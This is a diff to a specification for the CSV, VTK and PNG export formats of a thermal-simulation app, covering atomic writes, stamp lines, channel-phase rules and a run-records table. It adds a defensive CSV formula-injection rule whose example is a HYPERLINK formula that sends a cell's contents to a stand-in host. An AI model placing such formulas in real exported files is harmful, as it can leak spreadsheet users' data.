@@ -2,11 +2,21 @@
 
 Contract for spec 1C, native app only. Two writers that follow this page must produce byte-identical files from the same result, stamp and export time. Format id: `cryostudio-export-1`.
 
+This page was drafted with spec 1C under `docs/specs/drafts/docs/` and committed here by E17 step 1C.7, corrected against the builders at that commit (`native/apps/cryostudio/export_tables.cpp`, `export_stamp.cpp`, `export_field_vtk.cpp`, `ui/transient/transient_results_model.cpp`, `native/libs/app/src/csv_format.cpp` and `run_record.cpp`). The rule for formula cells below is part of format 1 from this first committed version on.
+
+## Rules for every file
+
+- Every export file, CSV, VTK or PNG, from File > Export, the sweep window's Export CSV or headless `--export-dir`, is written through `writeExportFileAtomic` (`native/apps/cryostudio/export_write.hpp`): the bytes go to a temporary file in the destination's directory (`<name>.cryo-tmp-<pid>-<n>`), are flushed, and the temporary file is renamed over the final name. This is the write of the 1A atomic save (`writeProjectFileAtomic`). Files are written in binary: the bytes on disk are the bytes this page specifies.
+- A failed write leaves the destination as it was: an earlier file keeps its bytes, no partial file sits under the final name, and the temporary file is removed. The window reports the failure through its file-error message; the command line prints `<tool>: export write failed for '<path>': <reason>` and exits non-zero.
+- On Linux a new export file is created with mode 0600 (owner read and write), as a saved design is.
+
 ## Rules for every CSV file
 
 - Every CSV in the app is written through `csv_format` (`native/libs/app/include/cryo/app/csv_format.hpp`) and carries the stamp block below. Other specs (2E run history and sweep, 2D dP split rows) follow this page.
 - UTF-8 with a byte-order mark (EF BB BF). LF line endings, including after the last line. Comma separator, `.` decimal mark. No current writer turns the BOM off. The `bom` option exists for an external schema that cannot take one, such as the bench predicted CSV.
 - RFC 4180 quoting: a field is quoted only when it contains a comma, a double quote, CR or LF. An embedded quote is doubled.
+- Formula characters (step 1C.7). A text cell that starts with `=`, `+`, `-`, `@`, a tab or a carriage return is written with a single quote (`'`) in front, and the quoting rule above then applies to the result, so a spreadsheet shows the cell as text and never evaluates it. Example: the label `=HYPERLINK("http://x/?"&A1,"click")` is written `"'=HYPERLINK(""http://x/?""&A1,""click"")"`. This covers every text cell: labels and ids of sources and bodies, placement keys, warning codes and texts, headers built from a label (a transient series `<label>_C`, a run-record metric `Tj:<label>_K`), and the run-record and sweep cells (id, label, status, error, sweep id and field, warning codes). Numbers are never text cells: a value written by `csvNumber` or `csvInt` keeps its leading minus sign and gets no quote.
+- Stamp values are not quoted. Where a stamp value holds a comma, a spreadsheet splits the line there, so a piece after a comma that starts with `=`, `+`, `-`, `@` or a tab gets the same single quote. No stamp value the app writes today holds a comma unless a user-chosen id does (the loop `station` line).
 - Real numbers: `%.17g` of the value after unit conversion. Counts, ids, bins and iterations: `%lld`. Booleans: `true` or `false`.
 - A non-finite value or an absent optional value is an empty field.
 - Units: every GUI CSV uses screen units, named in each header or in the `unit` column. Headless SI dumps owned by other specs are not GUI exports.
@@ -15,7 +25,8 @@ Contract for spec 1C, native app only. Two writers that follow this page must pr
 - Unit strings: `C`, `K`, `bar`, `kPa`, `g/s`, `W`, `cm2`, `mm`, `K/W`, `W/m2K`, `g`, `%`, and empty for dimensionless values.
 - Stamp lines start with `#` and have the form `# key: value`. Readers that need a plain table skip them (pandas: `comment='#'`). Excel opens the file by double-click only when the Windows list separator is a comma; otherwise use Data > From Text/CSV with comma and `.`.
 - Versioning: adding a column or a long-format row is additive and keeps `cryostudio-export-1`. Removing or renaming one bumps the format id.
-- Default file name: the table id with `_` replaced by `-`, then `-YYYY-MM-DD.csv`. Headless `--export-dir <dir>` (the directory must exist; files are overwritten) writes `<table id>.csv` and `temperature_field.vtk`. The window's File > Export uses the same rule for the VTK: `temperature-field-YYYY-MM-DD.vtk`.
+- Default file name: the table id with `_` replaced by `-`, then `-YYYY-MM-DD.csv` (local date). Headless `--export-dir <dir>` (the directory must exist; an existing file is replaced as "Rules for every file" says) writes `<table id>.csv` and `temperature_field.vtk`. The window's File > Export uses the same rule for the VTK: `temperature-field-YYYY-MM-DD.vtk`.
+- The save dialog. On Windows it is the system's save dialog, which asks before it replaces a file and adds the item's extension to a name typed without one. On Linux it is zenity with `--confirm-overwrite`, and the app adds the item's extension (`csv`, `vtk`, `png`) to a returned name whose last component has none.
 
 ## Stamp block
 
@@ -32,9 +43,12 @@ The BOM is followed by these lines in this order, then the header row:
 # mesh: <see below>
 # station: <branch id>/<station id>       (plate tables from a loop run only)
 # exported_utc: YYYY-MM-DDTHH:MM:SSZ
+# cancelled: true; partial; reached_t_s=<v>; requested_duration_s=<v>   (transient_march of a cancelled march only)
 ```
 
-exported_utc is the wall clock in the GUI and the `--export-time` value headless.
+exported_utc is the wall clock in the GUI and the `--export-time` value headless (a headless sweep with no `--export-time` writes `unavailable`).
+
+cancelled (step 1C.7) is written only in a `transient_march` file whose march the user cancelled. The engine returns such a march as ok with the completed prefix, so the rows stop at `reached_t_s`, the last `t_s` of the file, and not at the duration the march was asked to run, `requested_duration_s`. Both values are `%.17g`, in seconds. A march that was not cancelled has no such line, and its file is byte-identical to what it was before the line existed. The line is additive (E17 ruling 20): no format bump.
 
 `releaseLine()` (build_info) is `Cryo Studio <app_version> (<commit, first 12>)`; with no commit it ends `(unknown)`. The PNG footer and the VTK title start with it. About (spec 1D) shows it through `aboutReleaseLine(identity, name)`, with `releaseLine()` as the identity.
 
@@ -42,7 +56,7 @@ engine_version is `engineStamp(result)` from export_stamp, the same string spec 
 
 - Cycle tables: `CYCLE_ENGINE_VERSION` from `native/libs/cycle/include/cryo/cycle/constants.hpp`. SystemResult carries no version, so this is the exporting build's constant. `TS_CYCLE_ENGINE_VERSION` in `cryo/types.hpp` is a different string and is not used.
 - Plate tables: `provenance.engineVersion`, then `;tec=<v>`, `;ihs=<v>`, `;coupled=<v>`, `;channels=<v>` for each optional version present, then `;adaptive=<algorithmVersion>` for adaptive results. `;channels=` is `provenance.channelsEngineVersion`, present on Adaptive single-phase results only (spec 2D, `e7-sp-native-1.0.0`); a Uniform single-phase result carries that version as `provenance.engineVersion`. With no provenance block (E0 results) it is `NATIVE_ENGINE_VERSION`, the default of `ResultProvenance::engineVersion`. A loop run prefixes `plate-loop=<PlateLoopResult.engineVersion>;`.
-- Transient: the seed plate rule above.
+- Transient: the plate rule above applied to the transient result's own provenance (`engineStamp(const TransientResult&)`, E17 ruling 19), so the file names the transient engine that ran (E9 or E16).
 - Every optional version field of `ResultProvenance` is listed. A new field is added here and in `engineStamp` in the same PR. Spec 2D added `channelsEngineVersion` this way, as `;channels=<v>` after `;coupled=<v>` and before `;adaptive=`. The addition is additive: no format bump.
 - `knownEngineVersions()` in export_stamp lists every version constant the build defines. Each `;`-separated component of an engine_version, without its `key=` prefix, is one of them. Spec 2E uses the list for its engine-updated check.
 
@@ -95,8 +109,8 @@ Header: `scope,quantity,value,unit,note`
 Header: `scope,quantity,value,unit,note`
 
 - `plate`: T_max C; T_max_x, T_max_y, T_max_z mm; T_base_avg C; R_jc K/W; dT_to_coolant K (Rjc times totalPower, as on screen); total_power W; wetted_area cm2; energy_balance % (relError times 100); Q_in W; Q_out W; iterations; residual.
-- `channels` (if present): converged; total_dP kPa; duty W; mixed_exit_T C (single-phase or supercritical) or mixed_exit_superheat K (two-phase); outer_iterations.
-- `channel<id>`: mdot g/s; dP kPa; exit_quality (two-phase, if present); exit_superheat K (two-phase); exit_T C, the last Tf value (single-phase or supercritical); dryout; dryout_margin K; h_mean W/m2K; charge g; length mm; then, only for a channel whose result carries `dPParts`, dP_friction kPa, dP_ports kPa and dP_accel kPa (spec 2D).
+- `channels` (if present): converged; total_dP kPa; duty W; then, by the result-level phase `PlateChannelsResult.phase` as the panel's "Mixed exit" row: for a single-phase or supercritical result, mixed_exit_T C only when the engine set `mixedExitTemperature` (no row otherwise); for a two-phase result or one with no phase, mixed_exit_superheat K; then outer_iterations.
+- `channel<id>`: mdot g/s; dP kPa; then, per channel (E17 ruling 18: the channel's own `ChannelResult::phase`, else the result's phase), for a single-phase or supercritical channel exit_T C, the last Tf value (empty when Tf is empty), and for any other channel exit_quality (if present) and exit_superheat K; then dryout; dryout_margin K; h_mean W/m2K; charge g; length mm; then, only for a channel whose result carries `dPParts`, dP_friction kPa, dP_ports kPa and dP_accel kPa (spec 2D).
 - `solve_for` (if present): allowable_power W; achieved_junction_T C; converged; solves.
 - `warning`: quantity is the code, value is the severity, note is the message.
 
@@ -106,7 +120,7 @@ Which rows appear follows the Plate results panel model, so screen and file agre
 
 Header: `channel_id,bin,s_mm,T_fluid_C,P_bar,quality,h_W_per_m2K,q_wall_W_per_cm2`
 
-One row per channel per bin, in `channels` order, for bins 0 to len(s) minus 1. A per-bin vector shorter than `s` gives an empty field. `quality` is written only when `ChannelsResult.phase` is absent or TwoPhase; it is empty for SinglePhase and Supercritical.
+One row per channel per bin, in `channels` order, for bins 0 to len(s) minus 1. A per-bin vector shorter than `s` gives an empty field. `quality` is decided per channel (E17 ruling 18): it is empty for a channel whose own `ChannelResult::phase`, or the result's `PlateChannelsResult::phase` when the channel's is absent, is SinglePhase or Supercritical, and written otherwise.
 
 ## plate_sources
 
@@ -117,11 +131,18 @@ Rows appear in kind order: estimate, contact, body, placement. Columns not liste
 - `estimate` (uniform results; the rows the panel shows from `junctionEstimates`): key, cell_count (columns), T_junction_avg_C (meanT).
 - `contact`: key (the label, or `source <n>` counting from 1), applied_power_W, T_base_avg_C, T_junction_avg_C (junctionTemp), T_junction_peak_C, R_contact_Kmm2_per_W. note is `on IHS` when onIhs is set.
 - `body`: key (id), applied_power_W, cell_count, T_junction_peak_C (junctionTemp), T_mean_C, T_mating_avg_C, R_contact_Kmm2_per_W (interfaceR), interface_drop_K. note is the fidelity, or `not placed` when cellCount is 0.
-- `placement`: key `<key> (<kind>)`, applied_power_W, cell_count, landed_area_mm2, flux_W_per_cm2, depth_cells.
+- `body` temperatures are written only for a placed body (cellCount above 0); R_contact_Kmm2_per_W and interface_drop_K only when the body has an interface resistance.
+- `placement`: key `<key> (<kind>)`, applied_power_W, cell_count, landed_area_mm2, flux_W_per_cm2, depth_cells (uniform results only; an adaptive result leaves it empty).
 
 ## transient_march
 
-The stamp block, then `t_s` and the columns from `transientCsvColumns`. Every temperature series is converted with `toC` and its suffix is `_C`, not `_K`. Pool and film columns keep their names and SI units. Non-finite cells are empty (they were `nan` before format 1).
+The stamp block, then `t_s` and the columns from `transientCsvColumns`. Every temperature series is converted with `toC` and its suffix is `_C`, not `_K`; the series header is the series label and `_C`, a text cell under the formula rule. Pool and film columns keep their names and SI units. Non-finite cells are empty (they were `nan` before format 1). input_hash and mesh are `unavailable`. A cancelled march adds the `cancelled` stamp line (see "Stamp block").
+
+## run_records (run history and sweep)
+
+Written by `runRecordsCsv` (`native/libs/app/include/cryo/app/run_record.hpp`) through `csv_format`: the sweep window's Export CSV (`sweep-<field>-YYYY-MM-DD.csv`) in screen units, and the headless `--dump-sweep-csv` in SI units (a headless dump, not a GUI export; its `status` column is empty). The stamp block is the one above with `table: run_records`; `engine_version`, `input_hash` and `inputs_current` read `per-row` and `mesh` reads `unavailable`, because each row carries its own.
+
+Header: `id,kind,label,created_utc,status,engine_version,input_hash,backend,ok,error,sweep_id,sweep_field,sweep_value[_<unit>]`, then one `<key>[_<unit>]` column per metric (the union over the rows, in order of first appearance), then `warnings` (codes joined by `;`). A `/` in a unit suffix is written `_per_`. A missing or non-finite value is an empty cell. Every text cell, the user's run label included, follows the formula rule.
 
 ## Temperature field: legacy VTK, binary
 
